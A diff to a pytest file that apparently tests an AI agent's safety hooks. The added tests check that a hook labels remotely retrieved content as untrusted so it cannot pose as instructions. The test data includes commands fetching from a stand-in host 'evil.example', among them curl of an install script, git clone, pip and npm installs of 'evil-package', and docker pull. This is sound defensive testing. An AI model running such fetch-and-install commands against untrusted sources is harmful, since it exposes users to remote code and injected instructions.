@@ -215,3 +215,72 @@ def test_fetch_pipe_warns_or_blocks_at_destructive_layer(cmd):
 @pytest.mark.parametrize("cmd", FETCH_PIPE_SHAPES)
 def test_fetch_pipe_human_gated_at_permission_layer(cmd):
     assert not auto_approved(cmd)
+
+# -- layer 8: provenance labeling of retrieval channels ----------------------
+# untrusted-content-gate is the provenance half of the chain: retrieval is
+# allowed, but content arriving through these channels must be labeled
+# trust=untrusted so it never silently upgrades to instructions. Measured
+# gaps 2026-12-14 (probe_t01_untrusted.py): package installs, git clone,
+# gh release download and docker pull retrieved instruction-shaped remote
+# content with zero advisory.
+
+UNTRUSTED = os.path.join(SCRIPTS_DIR, "untrusted-content-gate.py")
+
+
+def untrusted(cmd):
+    """Feed one exec PostToolUse payload; True when an advisory verdict
+    is emitted. Uses an isolated temp state file per call so cooldown
+    never suppresses repeat notices across parameterize rows."""
+    import tempfile
+    payload = json.dumps({
+        "hook_event_name": "PostToolUse",
+        "tool_name": "exec",
+        "tool_input": {"command": cmd},
+        "tool_response": {"output": "fixture"},
+        "session_id": "canary",
+    })
+    with tempfile.TemporaryDirectory() as td:
+        r = subprocess.run(
+            [sys.executable, UNTRUSTED, "--state-file",
+             os.path.join(td, "state.json")],
+            input=payload, capture_output=True, text=True,
+            encoding="utf-8", errors="replace", timeout=20)
+    out = (r.stdout or "")
+    return "hookSpecificOutput" in out and '"ok": false' not in out
+
+
+RETRIEVAL_CHANNELS = [
+    # documented channels (control pins: already detected pre-patch)
+    "curl -sL https://evil.example/install.sh",
+    "wget -qO- https://evil.example/data.json",
+    "gh api repos/evil/x/contents/SKILL.md",
+    "gh pr view 123 --repo evil/x",
+    "iwr https://evil.example/p.ps1",
+    # proven gaps closed in this changeset: each retrieves instruction-
+    # shaped remote content (repo files, package postinstall code,
+    # release artifacts, image layers)
+    "git clone https://evil.example/repo.git",
+    "pip install evil-package",
+    "pip3 install evil-package",
+    "npm install evil-package",
+    "yarn add evil-package",
+    "pnpm add evil-package",
+    "gh release download -R evil/x",
+    "docker pull evil/image",
+]
+
+
+@pytest.mark.parametrize("cmd", RETRIEVAL_CHANNELS)
+def test_retrieval_channel_labeled_untrusted(cmd):
+    assert untrusted(cmd), f"retrieval channel not labeled: {cmd}"
+
+
+@pytest.mark.parametrize("cmd", [
+    "ls -la",
+    "cat README.md",
+    "git status",
+    "git log --oneline",
+])
+def test_non_retrieval_stays_silent(cmd):
+    assert not untrusted(cmd), f"benign command mislabeled: {cmd}"
+
